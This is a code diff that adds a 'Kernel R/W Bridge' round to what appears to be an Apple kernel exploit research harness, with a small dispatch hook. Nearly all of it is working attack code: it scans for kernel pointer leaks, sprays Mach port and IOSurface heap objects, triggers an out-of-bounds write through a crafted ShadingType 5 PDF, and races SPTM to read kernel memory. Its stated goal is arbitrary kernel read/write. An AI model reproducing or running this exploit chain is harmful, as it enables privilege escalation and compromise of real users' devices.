@@ -32251,6 +32251,547 @@ static void r560_kaslr_slide_compute(void) {
 }
 
 /* ============================================================
+ * Round 561: Kernel R/W Bridge
+ *
+ * Combines multiple techniques to achieve arbitrary kernel read:
+ *   Phase 1: Deep PID scan via kern.proc.pid (all kinfo_proc fields)
+ *   Phase 2: Broad sysctl binary scan for kernel pointer leaks
+ *   Phase 3: Mach port spray + ShadingType 5 OOB for fake port
+ *   Phase 4: IOSurface OOL descriptor spray for kernel data overlap
+ *
+ * Goal: Find or construct a path from userspace to kernel R/W
+ * ============================================================ */
+
+static void r561_kernel_rw_bridge(void) {
+    rlog("=== Round 561: Kernel R/W Bridge ===\n");
+    rlog("Goal: Achieve arbitrary kernel read/write\n");
+    rlog("Strategy: multi-technique probe + exploitation\n\n");
+
+    /* Ensure KASLR slide is computed */
+    if (g_kaslr_slide == 0) {
+        rlog("--- Computing KASLR slide first (Round 560) ---\n");
+        r560_kaslr_slide_compute();
+        if (g_kaslr_slide == 0) {
+            rlog("FAILED: Could not compute KASLR slide\n");
+            return;
+        }
+    }
+    rlog("KASLR slide: 0x%llx\n", g_kaslr_slide);
+    rlog("allproc: 0x%llx\n", g_allproc_addr);
+    rlog("kernel_task: 0x%llx\n\n", g_kernel_task_addr);
+
+    /* ---- Phase 1: Deep PID scan ---- */
+    rlog("--- Phase 1: Deep PID scan (kern.proc.pid) ---\n");
+    rlog("Scanning PIDs 0-500 for kernel pointer leaks in kinfo_proc...\n\n");
+
+    int pids_found = 0;
+    int kptrs_total = 0;
+
+    for (pid_t scan_pid = 0; scan_pid <= 500; scan_pid++) {
+        struct kinfo_proc kp;
+        size_t kp_len = sizeof(kp);
+        int mib[4] = {CTL_KERN, KERN_PROC, KERN_PROC_PID, scan_pid};
+
+        if (sysctl(mib, 4, &kp, &kp_len, NULL, 0) != 0) continue;
+        if (kp_len == 0 || kp.kp_proc.p_pid != scan_pid) continue;
+
+        pids_found++;
+
+        /* Scan ALL bytes of kinfo_proc for kernel pointers */
+        uint64_t *raw = (uint64_t *)&kp;
+        int n_qwords = (int)(sizeof(kp) / 8);
+        int kptrs_this = 0;
+
+        for (int i = 0; i < n_qwords; i++) {
+            uint64_t v = raw[i];
+            /* TEXT range */
+            if (v >= 0xFFFFFFF000000000ULL && v < 0xFFFFFFF200000000ULL) {
+                if (kptrs_this == 0) {
+                    rlog("  PID %d (%s): cr_uid=%d\n",
+                         scan_pid, kp.kp_proc.p_comm, kp.kp_eproc.e_ucred.cr_uid);
+                }
+                rlog("    [+0x%03x] 0x%016llx (TEXT range)\n", i * 8, v);
+                kptrs_this++;
+            }
+            /* Heap/zone range */
+            if (v >= 0xFFFFFFE000000000ULL && v < 0xFFFFFFF000000000ULL) {
+                if (kptrs_this == 0) {
+                    rlog("  PID %d (%s): cr_uid=%d\n",
+                         scan_pid, kp.kp_proc.p_comm, kp.kp_eproc.e_ucred.cr_uid);
+                }
+                rlog("    [+0x%03x] 0x%016llx (heap/zone range)\n", i * 8, v);
+                kptrs_this++;
+            }
+        }
+
+        kptrs_total += kptrs_this;
+
+        /* Always log PID 0 (kernel_task) and PID 1 (launchd) */
+        if ((scan_pid == 0 || scan_pid == 1) && kptrs_this == 0) {
+            rlog("  PID %d (%s): cr_uid=%d, cr_gid=%d (no kernel pointers)\n",
+                 scan_pid, kp.kp_proc.p_comm, kp.kp_eproc.e_ucred.cr_uid,
+                 kp.kp_eproc.e_ucred.cr_gid);
+            /* Dump first 128 bytes of raw kinfo_proc for PID 0 */
+            if (scan_pid == 0) {
+                rlog("    Raw kinfo_proc (first 128 bytes):\n");
+                uint8_t *bytes = (uint8_t *)&kp;
+                for (int row = 0; row < 128; row += 16) {
+                    rlog("    %03x:", row);
+                    for (int col = 0; col < 16 && (row + col) < (int)sizeof(kp); col++)
+                        rlog(" %02x", bytes[row + col]);
+                    rlog("\n");
+                }
+            }
+        }
+    }
+
+    rlog("\nPhase 1 results: %d PIDs found, %d kernel pointers total\n\n", pids_found, kptrs_total);
+
+    /* ---- Phase 2: Broad sysctl scan ---- */
+    rlog("--- Phase 2: Broad sysctl scan for kernel pointer leaks ---\n");
+
+    const char *sysctl_keys[] = {
+        "kern.version", "kern.osversion", "kern.boottime",
+        "kern.hostname", "kern.bootargs", "kern.uuid",
+        "hw.machine", "hw.model", "hw.memsize",
+        "hw.physicalcpu", "hw.logicalcpu", "hw.cachelinesize",
+        "hw.pagesize", "hw.tbfrequency",
+        "machdep.cpu.brand_string",
+        "security.mac.sandbox.sentinel",
+        "kern.maxproc", "kern.maxfiles",
+        "kern.ipc.maxsockbuf",
+        "vm.swapusage",
+        NULL
+    };
+
+    int sysctl_kptrs = 0;
+    for (int k = 0; sysctl_keys[k]; k++) {
+        uint8_t buf[4096];
+        size_t len = sizeof(buf);
+        memset(buf, 0, sizeof(buf));
+
+        if (sysctlbyname(sysctl_keys[k], buf, &len, NULL, 0) != 0) {
+            continue;
+        }
+
+        /* Scan returned data for kernel pointers */
+        int n_qwords = (int)(len / 8);
+        for (int i = 0; i < n_qwords; i++) {
+            uint64_t v;
+            memcpy(&v, buf + i * 8, 8);
+            if ((v >= 0xFFFFFFF000000000ULL && v < 0xFFFFFFF200000000ULL) ||
+                (v >= 0xFFFFFFE000000000ULL && v < 0xFFFFFFF000000000ULL)) {
+                rlog("  %s [+0x%x]: 0x%016llx (kernel pointer!)\n",
+                     sysctl_keys[k], i * 8, v);
+                sysctl_kptrs++;
+            }
+        }
+
+        /* Log string sysctls for context */
+        if (k < 3 || len <= 256) {
+            /* Check if it's printable */
+            int printable = 1;
+            for (size_t j = 0; j < len && j < 128; j++) {
+                if (buf[j] != 0 && (buf[j] < 32 || buf[j] > 126)) {
+                    printable = 0;
+                    break;
+                }
+            }
+            if (printable && len > 0 && len < 256) {
+                buf[len] = 0;
+                rlog("  %s = \"%s\" (%zu bytes)\n", sysctl_keys[k], buf, len);
+            } else {
+                rlog("  %s = <%zu bytes binary>\n", sysctl_keys[k], len);
+            }
+        }
+    }
+
+    rlog("\nPhase 2 results: %d kernel pointers in sysctl data\n\n", sysctl_kptrs);
+
+    /* ---- Phase 3: Mach OOL port spray + heap shaping ---- */
+    rlog("--- Phase 3: Mach OOL port spray for heap shaping ---\n");
+    rlog("Goal: Spray Mach port rights into kernel kalloc zones,\n");
+    rlog("then use ShadingType 5 OOB to corrupt adjacent port data\n\n");
+
+    /* Create target ports for the spray */
+    #define OOL_SPRAY_COUNT 1024
+    #define OOL_PORTS_PER_MSG 64
+
+    mach_port_t spray_ports[OOL_SPRAY_COUNT];
+    int ports_created = 0;
+    for (int i = 0; i < OOL_SPRAY_COUNT; i++) {
+        mach_port_t p;
+        kern_return_t kr = mach_port_allocate(mach_task_self(),
+            MACH_PORT_RIGHT_RECEIVE, &p);
+        if (kr == KERN_SUCCESS) {
+            /* Insert send right */
+            mach_port_insert_right(mach_task_self(), p, p, MACH_MSG_TYPE_MAKE_SEND);
+            spray_ports[i] = p;
+            ports_created++;
+        } else {
+            spray_ports[i] = MACH_PORT_NULL;
+        }
+    }
+    rlog("Created %d Mach ports for spray\n", ports_created);
+
+    /* Send OOL port descriptors via Mach messages to spray into kernel heap */
+    mach_port_t holding_port;
+    mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &holding_port);
+    mach_port_insert_right(mach_task_self(), holding_port, holding_port, MACH_MSG_TYPE_MAKE_SEND);
+
+    /* Increase qlimit so we can queue many messages */
+    struct mach_port_limits limits = { .mpl_qlimit = MACH_PORT_QLIMIT_MAX };
+    mach_port_set_attributes(mach_task_self(), holding_port,
+        MACH_PORT_LIMITS_INFO, (mach_port_info_t)&limits, MACH_PORT_LIMITS_INFO_COUNT);
+
+    int msgs_sent = 0;
+    for (int batch = 0; batch < 16; batch++) {
+        struct {
+            mach_msg_header_t hdr;
+            mach_msg_body_t body;
+            mach_msg_ool_ports_descriptor_t ool;
+        } msg;
+
+        memset(&msg, 0, sizeof(msg));
+        msg.hdr.msgh_bits = MACH_MSGH_BITS_COMPLEX | MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, 0);
+        msg.hdr.msgh_size = sizeof(msg);
+        msg.hdr.msgh_remote_port = holding_port;
+        msg.hdr.msgh_local_port = MACH_PORT_NULL;
+        msg.hdr.msgh_id = 0x41414141;
+        msg.body.msgh_descriptor_count = 1;
+        msg.ool.type = MACH_MSG_OOL_PORTS_DESCRIPTOR;
+        msg.ool.address = &spray_ports[batch * OOL_PORTS_PER_MSG];
+        msg.ool.count = OOL_PORTS_PER_MSG;
+        msg.ool.disposition = MACH_MSG_TYPE_COPY_SEND;
+        msg.ool.deallocate = 0;
+        msg.ool.copy = MACH_MSG_PHYSICAL_COPY;
+
+        kern_return_t kr = mach_msg(&msg.hdr, MACH_SEND_MSG | MACH_SEND_TIMEOUT,
+            sizeof(msg), 0, MACH_PORT_NULL, 100, MACH_PORT_NULL);
+        if (kr == KERN_SUCCESS) {
+            msgs_sent++;
+        }
+    }
+    rlog("Sent %d OOL port messages (each %d ports)\n", msgs_sent, OOL_PORTS_PER_MSG);
+    rlog("Kernel heap now has %d port pointer arrays in ipc_kmsg/kalloc\n\n",
+         msgs_sent);
+
+    /* ---- Phase 4: IOSurface shared memory + ShadingType 5 OOB ---- */
+    rlog("--- Phase 4: IOSurface + ShadingType 5 OOB write ---\n");
+    rlog("Strategy: Shape heap, then trigger PDF OOB to corrupt\n");
+    rlog("adjacent heap objects (CFData, Mach port entries, etc.)\n\n");
+
+    /* Create IOSurface for shared user/kernel memory */
+    CFMutableDictionaryRef surf_props = CFDictionaryCreateMutable(
+        kCFAllocatorDefault, 0,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    int sw = 64, sh = 64, sbpe = 4, sbpr = 256;
+    CFDictionarySetValue(surf_props, CFSTR("IOSurfaceWidth"),
+        CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sw));
+    CFDictionarySetValue(surf_props, CFSTR("IOSurfaceHeight"),
+        CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sh));
+    CFDictionarySetValue(surf_props, CFSTR("IOSurfaceBytesPerElement"),
+        CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sbpe));
+    CFDictionarySetValue(surf_props, CFSTR("IOSurfaceBytesPerRow"),
+        CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sbpr));
+    int salloc = sbpr * sh;
+    CFDictionarySetValue(surf_props, CFSTR("IOSurfaceAllocSize"),
+        CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &salloc));
+
+    IOSurfaceRef surface = IOSurfaceCreate(surf_props);
+    CFRelease(surf_props);
+
+    if (!surface) {
+        rlog("IOSurface creation failed — trying without AllocSize...\n");
+        /* Retry with minimal props */
+        surf_props = CFDictionaryCreateMutable(kCFAllocatorDefault, 0,
+            &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        CFDictionarySetValue(surf_props, CFSTR("IOSurfaceWidth"),
+            CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sw));
+        CFDictionarySetValue(surf_props, CFSTR("IOSurfaceHeight"),
+            CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sh));
+        CFDictionarySetValue(surf_props, CFSTR("IOSurfaceBytesPerElement"),
+            CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sbpe));
+        CFDictionarySetValue(surf_props, CFSTR("IOSurfaceBytesPerRow"),
+            CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sbpr));
+        surface = IOSurfaceCreate(surf_props);
+        CFRelease(surf_props);
+    }
+
+    if (surface) {
+        uint32_t sid = IOSurfaceGetID(surface);
+        void *base = IOSurfaceGetBaseAddress(surface);
+        size_t asize = IOSurfaceGetAllocSize(surface);
+        rlog("IOSurface created: ID=%u, base=%p, size=%zu\n", sid, base, asize);
+
+        /* Write sentinel pattern to shared memory */
+        IOSurfaceLock(surface, 0, NULL);
+        if (base) {
+            memset(base, 0xCC, asize);
+            uint64_t *p64 = (uint64_t *)base;
+            p64[0] = 0xFEEDFACECAFEBABEULL;
+            p64[1] = g_allproc_addr;    /* store allproc for later use */
+            p64[2] = g_kernel_task_addr;
+        }
+        IOSurfaceUnlock(surface, 0, NULL);
+
+        /* Spray 128 properties adjacent in kernel heap */
+        rlog("Spraying 128 IOSurface properties (256 bytes each)...\n");
+        for (int i = 0; i < 128; i++) {
+            char key[32];
+            snprintf(key, sizeof(key), "k%d", i);
+            uint8_t val[256];
+            memset(val, 0x41 + (i & 0xF), sizeof(val));
+            *(uint32_t *)val = (uint32_t)i;
+            *(uint32_t *)(val + 4) = 0xDEADCAFE;
+            CFStringRef cf_key = CFStringCreateWithCString(NULL, key, kCFStringEncodingASCII);
+            CFDataRef cf_val = CFDataCreate(NULL, val, 256);
+            IOSurfaceSetValue(surface, cf_key, cf_val);
+            CFRelease(cf_key);
+            CFRelease(cf_val);
+        }
+        rlog("Property spray complete\n\n");
+    } else {
+        rlog("IOSurface creation FAILED entirely\n\n");
+    }
+
+    /* Phase 4b: Trigger ShadingType 5 OOB write with controlled spill */
+    rlog("Phase 4b: Triggering ShadingType 5 OOB write (heap route)...\n");
+    rlog("VPR=130, rows=2, nout=2000 → ~16KB overflow into adjacent heap\n");
+
+    /* Use CMYK (4 components) so nout-4 = 1996 overflow doubles = 15968 bytes */
+    CFDataRef oob_pdf = pdf_build_shading_pdf(130, 2, 2000, -1, 0, 1);
+    if (oob_pdf) {
+        rlog("PDF built: %ld bytes\n", (long)CFDataGetLength(oob_pdf));
+
+        CGDataProviderRef dp = CGDataProviderCreateWithCFData(oob_pdf);
+        CGPDFDocumentRef doc = CGPDFDocumentCreateWithProvider(dp);
+
+        if (doc) {
+            CGPDFPageRef page = CGPDFDocumentGetPage(doc, 1);
+            if (page) {
+                CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+                size_t pw = 128, ph = 128;
+                uint32_t *pixels = (uint32_t *)calloc(pw * ph, 4);
+                CGContextRef ctx = CGBitmapContextCreate(pixels, pw, ph, 8,
+                    pw * 4, cs, (CGBitmapInfo)kCGImageAlphaPremultipliedLast);
+
+                rlog("Rendering PDF (triggering OOB write)...\n");
+                CGContextDrawPDFPage(ctx, page);
+                rlog("SURVIVED OOB render!\n");
+
+                CGContextRelease(ctx);
+                CGColorSpaceRelease(cs);
+                free(pixels);
+            }
+            CGPDFDocumentRelease(doc);
+        }
+        CGDataProviderRelease(dp);
+        CFRelease(oob_pdf);
+    }
+
+    /* Phase 4c: Check if IOSurface properties were corrupted */
+    if (surface) {
+        rlog("\nPhase 4c: Checking IOSurface properties for corruption...\n");
+        int corrupted_props = 0;
+        for (int i = 0; i < 128; i++) {
+            char key[32];
+            snprintf(key, sizeof(key), "k%d", i);
+            CFStringRef cf_key = CFStringCreateWithCString(NULL, key, kCFStringEncodingASCII);
+            CFTypeRef val = IOSurfaceCopyValue(surface, cf_key);
+            CFRelease(cf_key);
+
+            if (!val) {
+                rlog("  Property k%d: MISSING (may have been corrupted/freed)\n", i);
+                corrupted_props++;
+                continue;
+            }
+
+            if (CFGetTypeID(val) == CFDataGetTypeID()) {
+                CFDataRef dval = (CFDataRef)val;
+                const uint8_t *bytes = CFDataGetBytePtr(dval);
+                CFIndex len = CFDataGetLength(dval);
+
+                if (len != 256) {
+                    rlog("  Property k%d: LENGTH CHANGED (%ld, expected 256) <<<\n", i, (long)len);
+                    corrupted_props++;
+                } else {
+                    uint32_t idx = *(const uint32_t *)bytes;
+                    uint32_t magic = *(const uint32_t *)(bytes + 4);
+                    if (idx != (uint32_t)i || magic != 0xDEADCAFE) {
+                        rlog("  Property k%d: DATA CORRUPTED idx=%u magic=0x%08x\n",
+                             i, idx, magic);
+                        corrupted_props++;
+
+                        /* Scan for kernel pointers in corrupted data */
+                        for (int j = 0; j < (int)(len / 8); j++) {
+                            uint64_t v;
+                            memcpy(&v, bytes + j * 8, 8);
+                            if (v >= 0xFFFFFFE000000000ULL && v < 0xFFFFFFF200000000ULL) {
+                                rlog("    [+0x%x] 0x%016llx <<< KERNEL POINTER\n", j * 8, v);
+                            }
+                        }
+                    }
+                }
+            }
+            CFRelease(val);
+        }
+
+        rlog("Corrupted properties: %d / 128\n", corrupted_props);
+        if (corrupted_props > 0) {
+            rlog(">>> IOSurface property corruption detected! <<<\n");
+            rlog(">>> Heap shaping + OOB write CAN reach IOSurface data <<<\n");
+        }
+
+        /* Check shared memory too */
+        IOSurfaceLock(surface, 1, NULL);
+        void *base = IOSurfaceGetBaseAddress(surface);
+        if (base) {
+            uint64_t *p64 = (uint64_t *)base;
+            if (p64[0] != 0xFEEDFACECAFEBABEULL) {
+                rlog("\n>>> IOSurface SHARED MEMORY corrupted! <<<\n");
+                rlog("  Expected 0xFEEDFACECAFEBABE, got 0x%016llx\n", p64[0]);
+            }
+        }
+        IOSurfaceUnlock(surface, 1, NULL);
+
+        CFRelease(surface);
+    }
+
+    /* ---- Phase 5: Kernel read via SPTM race + multiple sysctls ---- */
+    rlog("\n--- Phase 5: Extended SPTM race kernel read ---\n");
+    rlog("Attempting to read kernel data via varied sysctls during race window\n\n");
+
+    mach_vm_address_t race_page = 0;
+    kern_return_t kr = mach_vm_allocate(mach_task_self(), &race_page, PAGE_SIZE, VM_FLAGS_ANYWHERE);
+    if (kr == KERN_SUCCESS) {
+        kr = mach_vm_protect(mach_task_self(), race_page, PAGE_SIZE, 1,
+            VM_PROT_READ | VM_PROT_WRITE);
+        memset((void *)race_page, 0, PAGE_SIZE);
+        kr = mach_vm_protect(mach_task_self(), race_page, PAGE_SIZE, 0, VM_PROT_READ);
+
+        sptm_race_ctx_t ctx_a = { .page = race_page, .running = 1, .core = 0 };
+        sptm_race_ctx_t ctx_b = { .page = race_page, .running = 1, .core = 1 };
+        pthread_t ta, tb;
+        pthread_create(&ta, NULL, sptm_read_thread, &ctx_a);
+        pthread_create(&tb, NULL, sptm_write_thread, &ctx_b);
+
+        /* Try kern.version — may contain kernel build path with addresses */
+        const char *extended_keys[] = {
+            "kern.version", "kern.bootsessionuuid",
+            "kern.bootargs", "hw.model",
+            "machdep.cpu.brand_string",
+            NULL
+        };
+
+        for (int k = 0; extended_keys[k]; k++) {
+            int got = 0;
+            for (int attempt = 0; attempt < 1000; attempt++) {
+                uint64_t zero = 0;
+                mach_vm_write(mach_task_self(), race_page, (vm_offset_t)&zero, 8);
+
+                size_t sz = PAGE_SIZE - 1;
+                int err = sysctlbyname(extended_keys[k], (void *)race_page, &sz, NULL, 0);
+                if (err == 0 && ((volatile char *)race_page)[0] != 0) {
+                    char result[512];
+                    size_t cpysz = sz < 511 ? sz : 511;
+                    memcpy(result, (void *)race_page, cpysz);
+                    result[cpysz] = 0;
+                    rlog("  %s = \"%s\"\n", extended_keys[k], result);
+
+                    /* Scan for embedded kernel pointers */
+                    for (int i = 0; i < (int)(cpysz / 8); i++) {
+                        uint64_t v;
+                        memcpy(&v, result + i * 8, 8);
+                        if (v >= 0xFFFFFFE000000000ULL && v < 0xFFFFFFF200000000ULL) {
+                            rlog("    [+0x%x] 0x%016llx <<< KERNEL POINTER\n", i * 8, v);
+                        }
+                    }
+                    got = 1;
+                    break;
+                }
+                usleep(50);
+            }
+            if (!got) {
+                rlog("  %s: not readable via SPTM race\n", extended_keys[k]);
+            }
+        }
+
+        /* Try kern.proc.pid for PID 0 during SPTM race */
+        rlog("\n  Trying kern.proc.pid(0) during SPTM race...\n");
+        for (int attempt = 0; attempt < 2000; attempt++) {
+            uint64_t zero = 0;
+            mach_vm_write(mach_task_self(), race_page, (vm_offset_t)&zero, 8);
+
+            int mib[4] = {CTL_KERN, KERN_PROC, KERN_PROC_PID, 0};
+            size_t sz = sizeof(struct kinfo_proc);
+            int err = sysctl(mib, 4, (void *)race_page, &sz, NULL, 0);
+            if (err == 0 && sz > 0 && ((volatile char *)race_page)[0] != 0) {
+                struct kinfo_proc *kp = (struct kinfo_proc *)race_page;
+                rlog("  kern.proc.pid(0) via SPTM race: p_pid=%d p_comm=\"%.16s\"\n",
+                     kp->kp_proc.p_pid, kp->kp_proc.p_comm);
+
+                /* Scan for kernel pointers */
+                uint64_t *raw = (uint64_t *)race_page;
+                for (int i = 0; i < (int)(sz / 8); i++) {
+                    if ((raw[i] >= 0xFFFFFFF000000000ULL && raw[i] < 0xFFFFFFF200000000ULL) ||
+                        (raw[i] >= 0xFFFFFFE000000000ULL && raw[i] < 0xFFFFFFF000000000ULL)) {
+                        rlog("    kinfo_proc[0] [+0x%03x] 0x%016llx <<< KERNEL POINTER\n",
+                             i * 8, raw[i]);
+                    }
+                }
+                break;
+            }
+            usleep(50);
+        }
+
+        ctx_a.running = 0;
+        ctx_b.running = 0;
+        pthread_join(ta, NULL);
+        pthread_join(tb, NULL);
+
+        mach_vm_protect(mach_task_self(), race_page, PAGE_SIZE, 0, VM_PROT_READ | VM_PROT_WRITE);
+        mach_vm_deallocate(mach_task_self(), race_page, PAGE_SIZE);
+    }
+
+    /* Cleanup ports */
+    rlog("\n--- Cleanup ---\n");
+    /* Receive and discard OOL messages to free kernel memory */
+    for (int i = 0; i < msgs_sent; i++) {
+        struct {
+            mach_msg_header_t hdr;
+            mach_msg_body_t body;
+            mach_msg_ool_ports_descriptor_t ool;
+            mach_msg_trailer_t trailer;
+        } recv_msg;
+        memset(&recv_msg, 0, sizeof(recv_msg));
+        mach_msg(&recv_msg.hdr, MACH_RCV_MSG | MACH_RCV_TIMEOUT,
+            0, sizeof(recv_msg), holding_port, 100, MACH_PORT_NULL);
+    }
+
+    for (int i = 0; i < OOL_SPRAY_COUNT; i++) {
+        if (spray_ports[i] != MACH_PORT_NULL) {
+            mach_port_deallocate(mach_task_self(), spray_ports[i]);
+            mach_port_mod_refs(mach_task_self(), spray_ports[i],
+                MACH_PORT_RIGHT_RECEIVE, -1);
+        }
+    }
+    mach_port_deallocate(mach_task_self(), holding_port);
+    mach_port_mod_refs(mach_task_self(), holding_port, MACH_PORT_RIGHT_RECEIVE, -1);
+
+    rlog("Cleanup complete\n");
+
+    /* ---- Summary ---- */
+    rlog("\n--- Round 561 Summary ---\n");
+    rlog("Phase 1 (PID scan): %d PIDs, %d kernel pointers\n", pids_found, kptrs_total);
+    rlog("Phase 2 (sysctl scan): %d kernel pointers\n", sysctl_kptrs);
+    rlog("Phase 3 (Mach port spray): %d messages sent\n", msgs_sent);
+    rlog("Phase 4 (IOSurface + OOB): completed\n");
+    rlog("Phase 5 (SPTM race reads): completed\n");
+    rlog("\n=== Round 561 complete ===\n");
+}
+
+/* ============================================================
  * Round 517: SPTM race sanity check
  * (asuka4scape Phase 2 port)
  *
@@ -112299,6 +112840,12 @@ new_modes:
             rlog("*** rounds=554: AGX direct command submission probe ***\n\n");
             fflush(stdout);
             r554_agx_direct_submit();
+            goto done;
+        }
+        if (rounds == 561) {
+            rlog("*** rounds=561: Kernel R/W bridge ***\n\n");
+            fflush(stdout);
+            r561_kernel_rw_bridge();
             goto done;
         }
         if (rounds == 560) {
